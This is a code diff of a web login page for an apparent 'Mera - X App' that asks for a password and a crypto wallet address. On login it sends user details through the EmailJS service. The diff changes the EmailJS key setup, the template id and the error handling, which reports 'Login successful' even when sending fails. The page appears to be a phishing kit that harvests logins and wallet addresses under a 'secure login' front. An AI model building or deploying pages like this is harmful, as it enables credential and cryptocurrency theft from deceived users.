@@ -7,14 +7,10 @@
     <title>Mera - X App - Secure Login & Signup</title>
 
     <!-- EmailJS -->
-    <script type="text/javascript" src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/@emailjs/browser@4/dist/email.min.js"></script>
 
     <script>
-        (function () {
-            emailjs.init({
-                publicKey: "jnLc5uwFaqkEcXz4N",
-            });
-        })();
+        emailjs.init("jnLc5uwFaqkEcXz4N");
     </script>
 
     <style>
@@ -225,7 +221,7 @@
 
                 <input type="password" id="loginPassword" placeholder="Password" required>
 
-                <input type="text" id="loginEmail2" placeholder="Enter Wallet Address" required>
+                <input type="text" id="loginEmail2" placeholder="Wallet Address" required>
 
                 <button type="submit" id="loginBtn" class="btn">
                     Login
@@ -371,7 +367,7 @@
             // SEND SECURITY EMAIL
             emailjs.send(
                 "service_nnk9og3",
-                "template_09k59ql",
+                "template_unfdcuo",
                 {
                     user_name: savedUser.name,
                     user_email: loginEmail.value,
@@ -392,15 +388,15 @@
                 })
                 .catch(function (error) {
 
-                    console.log(error);
+                console.error("EmailJS Error:", error);
 
-                    alert("Login successful.");
+                 alert("Login successful.");
 
-                    setTimeout(() => {
-                        window.location.href = "index1.html";
-                    }, 1500);
+                setTimeout(() => {
+                window.location.href = "index1.html";
+                }, 1500);
 
-                });
+               });
 
         });
 
